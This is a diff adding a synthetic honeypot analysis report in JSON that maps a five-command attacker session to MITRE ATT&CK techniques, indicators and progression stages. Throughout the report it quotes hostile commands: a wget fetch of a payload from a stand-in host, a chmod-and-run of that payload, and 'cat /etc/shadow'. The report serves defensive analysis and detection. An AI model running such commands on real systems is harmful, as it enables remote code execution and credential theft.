@@ -1,0 +1,819 @@
+{
+  "schema_version": "3.0",
+  "session_id": "synthetic-demo-session",
+  "threat_level": "CRITICAL",
+  "threat_score": 10.0,
+  "total_commands": 5,
+  "attack_progression": "Active Exploitation / Escalation",
+  "tactics_observed": [],
+  "techniques": [
+    {
+      "tactic_id": "TA0007",
+      "tactic_name": "Discovery",
+      "category": "reconnaissance",
+      "evidence_commands": [
+        "id"
+      ],
+      "confidence": 0.85,
+      "technique_id": "T1033",
+      "technique_name": "System Owner/User Discovery",
+      "reference_url": "https://attack.mitre.org/techniques/T1033/",
+      "context_evidence": [
+        "uname -a"
+      ],
+      "mapping_source": "pattern_match",
+      "supporting_evidence": [
+        "id"
+      ]
+    },
+    {
+      "tactic_id": "TA0007",
+      "tactic_name": "Discovery",
+      "category": "reconnaissance",
+      "evidence_commands": [
+        "uname -a"
+      ],
+      "confidence": 0.85,
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "reference_url": "https://attack.mitre.org/techniques/T1082/",
+      "context_evidence": [
+        "id"
+      ],
+      "mapping_source": "pattern_match",
+      "supporting_evidence": [
+        "uname -a"
+      ]
+    },
+    {
+      "tactic_id": "TA0011",
+      "tactic_name": "Command and Control",
+      "category": "payload_delivery",
+      "evidence_commands": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+      ],
+      "confidence": 0.88,
+      "technique_id": "T1105",
+      "technique_name": "Ingress Tool Transfer",
+      "reference_url": "https://attack.mitre.org/techniques/T1105/",
+      "context_evidence": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ],
+      "mapping_source": "pattern_match",
+      "supporting_evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+      ]
+    },
+    {
+      "tactic_id": "TA0004",
+      "tactic_name": "Privilege Escalation",
+      "category": "execution",
+      "evidence_commands": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ],
+      "confidence": 0.85,
+      "technique_id": "T1548.001",
+      "technique_name": "Setuid and Setgid",
+      "reference_url": "https://attack.mitre.org/techniques/T1548/001/",
+      "context_evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+        "cat /etc/shadow"
+      ],
+      "mapping_source": "pattern_match",
+      "supporting_evidence": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ]
+    },
+    {
+      "tactic_id": "TA0005",
+      "tactic_name": "Defense Evasion",
+      "category": "execution",
+      "evidence_commands": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ],
+      "confidence": 0.75,
+      "technique_id": "T1222",
+      "technique_name": "File and Directory Permissions Modification",
+      "reference_url": "https://attack.mitre.org/techniques/T1222/",
+      "context_evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+        "cat /etc/shadow"
+      ],
+      "mapping_source": "pattern_match",
+      "supporting_evidence": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ]
+    },
+    {
+      "tactic_id": "TA0006",
+      "tactic_name": "Credential Access",
+      "category": "credential_access",
+      "evidence_commands": [
+        "cat /etc/shadow"
+      ],
+      "confidence": 0.9,
+      "technique_id": "T1003.008",
+      "technique_name": "OS Credential Dumping: /etc/passwd and /etc/shadow",
+      "reference_url": "https://attack.mitre.org/techniques/T1003/008/",
+      "context_evidence": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ],
+      "mapping_source": "pattern_match",
+      "supporting_evidence": [
+        "cat /etc/shadow"
+      ]
+    }
+  ],
+  "indicators": [
+    {
+      "type": "url",
+      "value": "https://sample.example/payload.sh",
+      "context": "download_location",
+      "command": "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+      "confidence": 0.95,
+      "hash_type": null,
+      "is_inferred": false,
+      "validation_status": "valid_syntax",
+      "source_attribution": "command_observation",
+      "evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+      ],
+      "scope": null
+    },
+    {
+      "type": "domain",
+      "value": "sample.example",
+      "context": "remote_host",
+      "command": "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+      "confidence": 0.9,
+      "hash_type": null,
+      "is_inferred": false,
+      "validation_status": "valid_syntax",
+      "source_attribution": "command_observation",
+      "evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+      ],
+      "scope": null
+    },
+    {
+      "type": "file_path",
+      "value": "/tmp/payload.sh",
+      "context": "staging_or_payload_path",
+      "command": "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+      "confidence": 0.88,
+      "hash_type": null,
+      "is_inferred": false,
+      "validation_status": "valid_syntax",
+      "source_attribution": "command_observation",
+      "evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+      ],
+      "scope": null
+    },
+    {
+      "type": "filename",
+      "value": "payload.sh",
+      "context": "command_filename",
+      "command": "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+      "confidence": 0.78,
+      "hash_type": null,
+      "is_inferred": false,
+      "validation_status": "valid_syntax",
+      "source_attribution": "command_observation",
+      "evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+      ],
+      "scope": null
+    },
+    {
+      "type": "tool",
+      "value": "wget",
+      "context": "attacker_utility",
+      "command": "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+      "confidence": 0.85,
+      "hash_type": null,
+      "is_inferred": false,
+      "validation_status": "valid_syntax",
+      "source_attribution": "command_observation",
+      "evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+      ],
+      "scope": null
+    },
+    {
+      "type": "file_path",
+      "value": "/etc/shadow",
+      "context": "credential_target",
+      "command": "cat /etc/shadow",
+      "confidence": 0.92,
+      "hash_type": null,
+      "is_inferred": false,
+      "validation_status": "valid_syntax",
+      "source_attribution": "command_observation",
+      "evidence": [
+        "cat /etc/shadow"
+      ],
+      "scope": null
+    }
+  ],
+  "attack_chain": {
+    "session_id": "synthetic-demo-session",
+    "total_commands": 5,
+    "stages": [
+      {
+        "stage_index": 1,
+        "category": "reconnaissance",
+        "label": "Reconnaissance",
+        "mitre_tactic_id": "N/A",
+        "commands": [
+          "id",
+          "uname -a"
+        ],
+        "start_time": "2026-01-01T00:00:00Z",
+        "end_time": "2026-01-01T00:00:03Z",
+        "command_count": 2
+      },
+      {
+        "stage_index": 2,
+        "category": "payload_delivery",
+        "label": "Payload Delivery",
+        "mitre_tactic_id": "N/A",
+        "commands": [
+          "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+        ],
+        "start_time": "2026-01-01T00:00:10Z",
+        "end_time": "2026-01-01T00:00:10Z",
+        "command_count": 1
+      },
+      {
+        "stage_index": 3,
+        "category": "execution",
+        "label": "Execution",
+        "mitre_tactic_id": "N/A",
+        "commands": [
+          "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+        ],
+        "start_time": "2026-01-01T00:00:13Z",
+        "end_time": "2026-01-01T00:00:13Z",
+        "command_count": 1
+      },
+      {
+        "stage_index": 4,
+        "category": "credential_access",
+        "label": "Credential Access",
+        "mitre_tactic_id": "N/A",
+        "commands": [
+          "cat /etc/shadow"
+        ],
+        "start_time": "2026-01-01T00:00:22Z",
+        "end_time": "2026-01-01T00:00:22Z",
+        "command_count": 1
+      }
+    ],
+    "unique_tactics": [],
+    "progression_level": "Active Exploitation / Escalation",
+    "transitions": [
+      "Reconnaissance -> Payload Delivery",
+      "Payload Delivery -> Execution",
+      "Execution -> Credential Access"
+    ]
+  },
+  "narrative_summary": "Session synthetic-demo-session exhibited CRITICAL threat activity across 5 commands. Attack progression reached 'Active Exploitation / Escalation'. Observed MITRE Tactics: Discovery (TA0007), Discovery (TA0007), Command and Control (TA0011), Privilege Escalation (TA0004), Defense Evasion (TA0005), Credential Access (TA0006). Extracted 6 indicators (url, file_path, tool, domain, filename), including 'https://sample.example/payload.sh'. Honeypot successfully contained all activity within virtual sandbox with zero host exposure.",
+  "session_info": {
+    "session_id": "synthetic-demo-session",
+    "total_commands": 5,
+    "created_at": "2026-01-01T00:00:00Z",
+    "hostname": "example-host"
+  },
+  "attacker_behavior": {
+    "attack_progression": "Active Exploitation / Escalation",
+    "tactics_observed": [],
+    "categories_observed": [
+      "reconnaissance",
+      "payload_delivery",
+      "execution",
+      "credential_access"
+    ],
+    "stage_transitions": [
+      "Reconnaissance -> Payload Delivery",
+      "Payload Delivery -> Execution",
+      "Execution -> Credential Access"
+    ]
+  },
+  "observed_attack_stages": [
+    {
+      "stage_index": 1,
+      "category": "reconnaissance",
+      "label": "Reconnaissance",
+      "mitre_tactic_id": "N/A",
+      "commands": [
+        "id",
+        "uname -a"
+      ],
+      "start_time": "2026-01-01T00:00:00Z",
+      "end_time": "2026-01-01T00:00:03Z",
+      "command_count": 2
+    },
+    {
+      "stage_index": 2,
+      "category": "payload_delivery",
+      "label": "Payload Delivery",
+      "mitre_tactic_id": "N/A",
+      "commands": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+      ],
+      "start_time": "2026-01-01T00:00:10Z",
+      "end_time": "2026-01-01T00:00:10Z",
+      "command_count": 1
+    },
+    {
+      "stage_index": 3,
+      "category": "execution",
+      "label": "Execution",
+      "mitre_tactic_id": "N/A",
+      "commands": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ],
+      "start_time": "2026-01-01T00:00:13Z",
+      "end_time": "2026-01-01T00:00:13Z",
+      "command_count": 1
+    },
+    {
+      "stage_index": 4,
+      "category": "credential_access",
+      "label": "Credential Access",
+      "mitre_tactic_id": "N/A",
+      "commands": [
+        "cat /etc/shadow"
+      ],
+      "start_time": "2026-01-01T00:00:22Z",
+      "end_time": "2026-01-01T00:00:22Z",
+      "command_count": 1
+    }
+  ],
+  "suspicious_command_sequences": [
+    {
+      "stage_index": 1,
+      "category": "reconnaissance",
+      "commands": [
+        "id",
+        "uname -a"
+      ],
+      "confidence": 0.6,
+      "is_inferred": false
+    },
+    {
+      "stage_index": 3,
+      "category": "execution",
+      "commands": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ],
+      "confidence": 0.6,
+      "is_inferred": false
+    }
+  ],
+  "command_line_indicators": [
+    {
+      "command": "id",
+      "attack_category": "reconnaissance",
+      "confidence": 0.8,
+      "timestamp": "2026-01-01T00:00:00Z",
+      "is_inferred": false,
+      "supporting_evidence": [
+        "id"
+      ]
+    },
+    {
+      "command": "uname -a",
+      "attack_category": "reconnaissance",
+      "confidence": 0.86,
+      "timestamp": "2026-01-01T00:00:03Z",
+      "is_inferred": false,
+      "supporting_evidence": [
+        "uname -a"
+      ]
+    },
+    {
+      "command": "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+      "attack_category": "payload_delivery",
+      "confidence": 0.93,
+      "timestamp": "2026-01-01T00:00:10Z",
+      "is_inferred": false,
+      "supporting_evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+      ]
+    },
+    {
+      "command": "chmod +x /tmp/payload.sh && /tmp/payload.sh",
+      "attack_category": "execution",
+      "confidence": 0.89,
+      "timestamp": "2026-01-01T00:00:13Z",
+      "is_inferred": false,
+      "supporting_evidence": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ]
+    },
+    {
+      "command": "cat /etc/shadow",
+      "attack_category": "credential_access",
+      "confidence": 0.95,
+      "timestamp": "2026-01-01T00:00:22Z",
+      "is_inferred": false,
+      "supporting_evidence": [
+        "cat /etc/shadow"
+      ]
+    }
+  ],
+  "download_locations": [
+    {
+      "type": "url",
+      "value": "https://sample.example/payload.sh",
+      "context": "download_location",
+      "command": "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+      "confidence": 0.95,
+      "hash_type": null,
+      "is_inferred": false,
+      "validation_status": "valid_syntax",
+      "source_attribution": "command_observation",
+      "evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+      ],
+      "scope": null
+    }
+  ],
+  "ioc_validation_summary": {
+    "total": 6,
+    "directly_observed": 6,
+    "inferred": 0,
+    "by_status": {
+      "valid_syntax": 6
+    },
+    "maliciousness_assessed": false
+  },
+  "technique_evidence": [
+    {
+      "tactic_id": "TA0007",
+      "tactic_name": "Discovery",
+      "category": "reconnaissance",
+      "evidence_commands": [
+        "id"
+      ],
+      "confidence": 0.85,
+      "technique_id": "T1033",
+      "technique_name": "System Owner/User Discovery",
+      "reference_url": "https://attack.mitre.org/techniques/T1033/",
+      "context_evidence": [
+        "uname -a"
+      ],
+      "mapping_source": "pattern_match",
+      "supporting_evidence": [
+        "id"
+      ]
+    },
+    {
+      "tactic_id": "TA0007",
+      "tactic_name": "Discovery",
+      "category": "reconnaissance",
+      "evidence_commands": [
+        "uname -a"
+      ],
+      "confidence": 0.85,
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "reference_url": "https://attack.mitre.org/techniques/T1082/",
+      "context_evidence": [
+        "id"
+      ],
+      "mapping_source": "pattern_match",
+      "supporting_evidence": [
+        "uname -a"
+      ]
+    },
+    {
+      "tactic_id": "TA0011",
+      "tactic_name": "Command and Control",
+      "category": "payload_delivery",
+      "evidence_commands": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+      ],
+      "confidence": 0.88,
+      "technique_id": "T1105",
+      "technique_name": "Ingress Tool Transfer",
+      "reference_url": "https://attack.mitre.org/techniques/T1105/",
+      "context_evidence": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ],
+      "mapping_source": "pattern_match",
+      "supporting_evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+      ]
+    },
+    {
+      "tactic_id": "TA0004",
+      "tactic_name": "Privilege Escalation",
+      "category": "execution",
+      "evidence_commands": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ],
+      "confidence": 0.85,
+      "technique_id": "T1548.001",
+      "technique_name": "Setuid and Setgid",
+      "reference_url": "https://attack.mitre.org/techniques/T1548/001/",
+      "context_evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+        "cat /etc/shadow"
+      ],
+      "mapping_source": "pattern_match",
+      "supporting_evidence": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ]
+    },
+    {
+      "tactic_id": "TA0005",
+      "tactic_name": "Defense Evasion",
+      "category": "execution",
+      "evidence_commands": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ],
+      "confidence": 0.75,
+      "technique_id": "T1222",
+      "technique_name": "File and Directory Permissions Modification",
+      "reference_url": "https://attack.mitre.org/techniques/T1222/",
+      "context_evidence": [
+        "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+        "cat /etc/shadow"
+      ],
+      "mapping_source": "pattern_match",
+      "supporting_evidence": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ]
+    },
+    {
+      "tactic_id": "TA0006",
+      "tactic_name": "Credential Access",
+      "category": "credential_access",
+      "evidence_commands": [
+        "cat /etc/shadow"
+      ],
+      "confidence": 0.9,
+      "technique_id": "T1003.008",
+      "technique_name": "OS Credential Dumping: /etc/passwd and /etc/shadow",
+      "reference_url": "https://attack.mitre.org/techniques/T1003/008/",
+      "context_evidence": [
+        "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+      ],
+      "mapping_source": "pattern_match",
+      "supporting_evidence": [
+        "cat /etc/shadow"
+      ]
+    }
+  ],
+  "progression": {
+    "session_id": "synthetic-demo-session",
+    "first_observed_at": "2026-01-01T00:00:00+00:00",
+    "last_observed_at": "2026-01-01T00:00:22+00:00",
+    "duration_seconds": 22.0,
+    "total_commands": 5,
+    "current_stage": "credential_access",
+    "stages": [
+      {
+        "stage": "reconnaissance",
+        "label": "Reconnaissance",
+        "mitre_tactic_id": "N/A",
+        "mitre_tactic_name": "Reconnaissance",
+        "is_inferred": false,
+        "confidence": 0.86,
+        "first_seen": "2026-01-01T00:00:00Z",
+        "last_seen": "2026-01-01T00:00:03Z",
+        "command_count": 2,
+        "evidence_commands": [
+          "id",
+          "uname -a"
+        ],
+        "techniques": [],
+        "revisit_count": 0,
+        "inferred_reason": null
+      },
+      {
+        "stage": "initial_access",
+        "label": "Payload Delivery",
+        "mitre_tactic_id": "N/A",
+        "mitre_tactic_name": "Payload Delivery",
+        "is_inferred": false,
+        "confidence": 0.93,
+        "first_seen": "2026-01-01T00:00:10Z",
+        "last_seen": "2026-01-01T00:00:10Z",
+        "command_count": 1,
+        "evidence_commands": [
+          "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+        ],
+        "techniques": [],
+        "revisit_count": 0,
+        "inferred_reason": null
+      },
+      {
+        "stage": "execution",
+        "label": "Execution",
+        "mitre_tactic_id": "N/A",
+        "mitre_tactic_name": "Execution",
+        "is_inferred": false,
+        "confidence": 0.89,
+        "first_seen": "2026-01-01T00:00:13Z",
+        "last_seen": "2026-01-01T00:00:13Z",
+        "command_count": 1,
+        "evidence_commands": [
+          "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+        ],
+        "techniques": [],
+        "revisit_count": 0,
+        "inferred_reason": null
+      },
+      {
+        "stage": "credential_access",
+        "label": "Credential Access",
+        "mitre_tactic_id": "N/A",
+        "mitre_tactic_name": "Credential Access",
+        "is_inferred": false,
+        "confidence": 0.95,
+        "first_seen": "2026-01-01T00:00:22Z",
+        "last_seen": "2026-01-01T00:00:22Z",
+        "command_count": 1,
+        "evidence_commands": [
+          "cat /etc/shadow"
+        ],
+        "techniques": [],
+        "revisit_count": 0,
+        "inferred_reason": null
+      }
+    ],
+    "stage_sequence": [
+      "reconnaissance",
+      "initial_access",
+      "execution",
+      "credential_access"
+    ],
+    "skipped_stages": [],
+    "revisited_stages": [],
+    "suspicious_combinations": [
+      {
+        "pattern_name": "Payload Staging & Execution",
+        "severity": "MEDIUM",
+        "description": "Attacker staged an external payload, altered execution permissions, and/or triggered execution.",
+        "matched_commands": [
+          "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+          "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+        ],
+        "mitre_tactics": [
+          "TA0001",
+          "TA0002"
+        ],
+        "confidence": 0.82
+      }
+    ],
+    "behavioural_shifts": [
+      {
+        "from_stage": "reconnaissance",
+        "to_stage": "initial_access",
+        "timestamp": "2026-01-01T00:00:10Z",
+        "description": "Attacker shifted behavior from Reconnaissance to Initial Access.",
+        "velocity": "rapid (<10s)",
+        "time_delta_seconds": 7.0
+      },
+      {
+        "from_stage": "initial_access",
+        "to_stage": "execution",
+        "timestamp": "2026-01-01T00:00:13Z",
+        "description": "Attacker shifted behavior from Initial Access to Execution.",
+        "velocity": "rapid (<10s)",
+        "time_delta_seconds": 3.0
+      },
+      {
+        "from_stage": "execution",
+        "to_stage": "credential_access",
+        "timestamp": "2026-01-01T00:00:22Z",
+        "description": "Attacker shifted behavior from Execution to Credential Access.",
+        "velocity": "rapid (<10s)",
+        "time_delta_seconds": 9.0
+      }
+    ],
+    "assessment": {
+      "primary_intent": "Credential harvesting and privilege compromise",
+      "sophistication_level": "Novice / Script-Assisted",
+      "current_posture": "Active Host Exploitation",
+      "progression_level": "Active Exploitation / Privilege Escalation",
+      "overall_confidence": 0.98,
+      "is_meaningful_attack_sequence": true,
+      "summary": "Adversary progressed through sequence [Reconnaissance -> Initial Access -> Execution -> Credential Access], demonstrating novice / script-assisted behavior. Observed 1 suspicious combinations. Current behavioural posture: Active Host Exploitation."
+    },
+    "explainability": {
+      "progression_level": {
+        "conclusion": "Active Exploitation / Privilege Escalation",
+        "evidence_stages": [
+          "reconnaissance",
+          "initial_access",
+          "execution",
+          "credential_access"
+        ],
+        "supporting_commands": [
+          "id",
+          "uname -a",
+          "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+          "chmod +x /tmp/payload.sh && /tmp/payload.sh",
+          "cat /etc/shadow"
+        ]
+      },
+      "stages_evidence": {
+        "reconnaissance": {
+          "label": "Reconnaissance",
+          "mitre_tactic_id": "N/A",
+          "is_inferred": false,
+          "confidence": 0.86,
+          "evidence_commands": [
+            "id",
+            "uname -a"
+          ],
+          "techniques": [],
+          "revisit_count": 0,
+          "inferred_reason": null
+        },
+        "initial_access": {
+          "label": "Payload Delivery",
+          "mitre_tactic_id": "N/A",
+          "is_inferred": false,
+          "confidence": 0.93,
+          "evidence_commands": [
+            "wget https://sample.example/payload.sh -O /tmp/payload.sh"
+          ],
+          "techniques": [],
+          "revisit_count": 0,
+          "inferred_reason": null
+        },
+        "execution": {
+          "label": "Execution",
+          "mitre_tactic_id": "N/A",
+          "is_inferred": false,
+          "confidence": 0.89,
+          "evidence_commands": [
+            "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+          ],
+          "techniques": [],
+          "revisit_count": 0,
+          "inferred_reason": null
+        },
+        "credential_access": {
+          "label": "Credential Access",
+          "mitre_tactic_id": "N/A",
+          "is_inferred": false,
+          "confidence": 0.95,
+          "evidence_commands": [
+            "cat /etc/shadow"
+          ],
+          "techniques": [],
+          "revisit_count": 0,
+          "inferred_reason": null
+        }
+      },
+      "suspicious_combinations_evidence": [
+        {
+          "pattern": "Payload Staging & Execution",
+          "severity": "MEDIUM",
+          "commands": [
+            "wget https://sample.example/payload.sh -O /tmp/payload.sh",
+            "chmod +x /tmp/payload.sh && /tmp/payload.sh"
+          ],
+          "reasoning": "Attacker staged an external payload, altered execution permissions, and/or triggered execution."
+        }
+      ],
+      "behavioural_shifts_evidence": [
+        {
+          "from_stage": "reconnaissance",
+          "to_stage": "initial_access",
+          "velocity": "rapid (<10s)",
+          "time_delta": 7.0,
+          "timestamp": "2026-01-01T00:00:10Z"
+        },
+        {
+          "from_stage": "initial_access",
+          "to_stage": "execution",
+          "velocity": "rapid (<10s)",
+          "time_delta": 3.0,
+          "timestamp": "2026-01-01T00:00:13Z"
+        },
+        {
+          "from_stage": "execution",
+          "to_stage": "credential_access",
+          "velocity": "rapid (<10s)",
+          "time_delta": 9.0,
+          "timestamp": "2026-01-01T00:00:22Z"
+        }
+      ],
+      "meaningful_attack_sequence_verdict": {
+        "is_meaningful": true,
+        "reasoning": "Corroborated by multi-stage transitions or correlated suspicious combinations."
+      }
+    },
+    "progression_level": "Active Exploitation / Privilege Escalation",
+    "confidence": 0.98,
+    "is_meaningful_attack_sequence": true
+  }
+}
